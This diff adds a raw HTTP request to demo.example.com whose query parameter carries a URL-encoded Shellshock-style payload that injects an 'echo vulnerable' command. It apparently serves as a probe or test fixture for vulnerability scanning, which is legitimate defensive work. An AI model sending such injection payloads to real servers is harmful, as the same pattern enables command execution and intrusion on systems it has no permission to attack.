@@ -1,0 +1,4 @@
+GET /a?s=()%0a{%0a:;};%0aecho%0avulnerable HTTP/1.1
+Host: demo.example.com
+Connection: close
+
